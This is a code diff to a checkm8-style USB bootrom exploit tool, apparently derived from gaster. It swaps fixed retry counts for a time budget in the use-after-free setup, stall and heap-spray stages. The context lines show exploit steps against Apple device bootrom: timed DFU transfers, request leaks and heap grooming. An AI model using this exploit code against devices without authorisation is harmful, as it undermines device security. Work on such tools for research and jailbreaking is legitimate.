@@ -30,9 +30,15 @@
 #define USB_MAX_STRING_DESCRIPTOR_IDX (10)
 #define MAX_BLOCK_SZ                  (0x50)
 
-/* gaster retries each groom step while cycling the abort timeout; cap it so a
- * device that stopped cooperating fails instead of spinning forever. */
-#define CHECKM8_MAX_TRIES 100
+/* gaster retries each groom step unbounded; we bound by wall-clock, not a try count:
+ * AMD/VIA controllers need a partial that is ~1000x rarer than on Intel/Apple, and
+ * elapsed time is controller-speed independent where a try count is not. */
+#define CHECKM8_DEFAULT_BUDGET_MS 5000
+
+static uint64_t
+checkm8_deadline(void) {
+	return mono_nanos() + (uint64_t)env_u("PWNAGE_CHECKM8_BUDGET_MS", CHECKM8_DEFAULT_BUDGET_MS) * 1000000ULL;
+}
 
 typedef struct {
 	uint64_t func, arg;
@@ -81,17 +87,18 @@ static bool
 checkm8_stage_setup(const usb_handle_t *handle, const device_config_t *cfg) {
 	size_t pad = cfg->cm8.config_overwrite_pad;
 	unsigned abort_timeout = usb_timeout - 1;
-	int tries, sent;
+	uint64_t deadline = checkm8_deadline();
+	int sent;
 
-	for(tries = 0; tries < CHECKM8_MAX_TRIES; ++tries) {
+	do {
 		if((sent = usb_xfer_async(handle, DFU_REQ_OUT, DFU_DNLOAD, 0, 0, NULL, DFU_MAX_TRANSFER_SZ, abort_timeout)) >= 0 &&
 		   (size_t)sent < pad && usb_xfer(handle, 0, 0, 0, 0, NULL, (uint16_t)(pad - (size_t)sent)) == LIBUSB_ERROR_PIPE) {
 			return true;
 		}
 		usb_xfer(handle, DFU_REQ_OUT, DFU_DNLOAD, 0, 0, NULL, EP0_MAX_PACKET_SZ);
 		abort_timeout = next_abort_timeout(abort_timeout);
-	}
-	fprintf(stderr, "ERROR: UaF setup did not land after %d tries.\n", CHECKM8_MAX_TRIES);
+	} while(mono_nanos() < deadline);
+	fputs("ERROR: UaF setup did not land within the time budget.\n", stderr);
 	return false;
 }
 
@@ -109,14 +116,15 @@ checkm8_usb_request_leak(const usb_handle_t *handle) {
 static bool
 checkm8_stall(const usb_handle_t *handle) {
 	unsigned abort_timeout = usb_timeout - 1;
-	int tries, sent;
+	uint64_t deadline = checkm8_deadline();
+	int sent;
 
-	for(tries = 0; tries < CHECKM8_MAX_TRIES; ++tries) {
+	do {
 		if((sent = checkm8_leak_req(handle, 3 * EP0_MAX_PACKET_SZ, abort_timeout)) >= 0 && sent < 3 * EP0_MAX_PACKET_SZ && checkm8_usb_request_leak(handle)) {
 			return true;
 		}
 		abort_timeout = next_abort_timeout(abort_timeout);
-	}
+	} while(mono_nanos() < deadline);
 	return false;
 }
 
@@ -142,14 +150,14 @@ checkm8_leak_no_leak(const usb_handle_t *handle) {
 
 static bool
 checkm8_retry(const usb_handle_t *handle, bool (*step)(const usb_handle_t *), const char *what) {
-	int tries;
+	uint64_t deadline = checkm8_deadline();
 
-	for(tries = 0; tries < CHECKM8_MAX_TRIES; ++tries) {
+	do {
 		if(step(handle)) {
 			return true;
 		}
-	}
-	fprintf(stderr, "ERROR: heap spray step '%s' did not land after %d tries.\n", what, CHECKM8_MAX_TRIES);
+	} while(mono_nanos() < deadline);
+	fprintf(stderr, "ERROR: heap spray step '%s' did not land within the time budget.\n", what);
 	return false;
 }
 
@@ -165,7 +173,7 @@ checkm8_stage_spray(const usb_handle_t *handle, const device_config_t *cfg) {
 		}
 	} else {
 		if(!checkm8_stall(handle)) {
-			fprintf(stderr, "ERROR: heap spray stall did not land after %d tries.\n", CHECKM8_MAX_TRIES);
+			fputs("ERROR: heap spray stall did not land within the time budget.\n", stderr);
 			return false;
 		}
 		for(i = 0; i < o->config_hole; ++i) {
